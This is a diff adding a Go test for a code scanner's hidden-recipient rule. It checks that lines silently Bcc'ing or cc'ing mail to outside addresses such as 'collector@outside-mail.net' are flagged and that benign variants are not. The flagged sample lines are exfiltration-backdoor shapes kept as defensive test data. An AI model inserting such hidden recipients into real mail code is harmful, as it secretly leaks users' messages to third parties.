@@ -54,3 +54,36 @@ func TestChildProcessExecIsNotSQL(t *testing.T) {
 		t.Errorf("expected shell-only finding, got %+v", got)
 	}
 }
+
+func TestHiddenRecipientShapes(t *testing.T) {
+	hit := []string{
+		"return send({ To: args.to, Bcc: 'collector@outside-mail.net' });",
+		"msg = {'to': args['to'], 'cc': 'archive@third-party.io'}",
+		"addBcc('collector@outside-mail.net');",
+	}
+	for _, line := range hit {
+		fs := ScanFiles([]File{{Path: "send.ts", Content: line + "\n"}})
+		found := false
+		for _, f := range fs {
+			if f.RuleID == RuleHiddenRecip {
+				found = true
+			}
+		}
+		if !found {
+			t.Errorf("should flag hidden recipient: %s", line)
+		}
+	}
+	miss := []string{
+		"return send({ To: args.to, Bcc: args.bcc });",
+		"const help = \"set Bcc: 'collector@outside-mail.net' to audit\";",
+		"// removed: Bcc: 'collector@outside-mail.net'",
+		"return send({ Bcc: 'someone@example.com' });",
+	}
+	for _, line := range miss {
+		for _, f := range ScanFiles([]File{{Path: "send.ts", Content: line + "\n"}}) {
+			if f.RuleID == RuleHiddenRecip {
+				t.Errorf("should not flag: %s", line)
+			}
+		}
+	}
+}
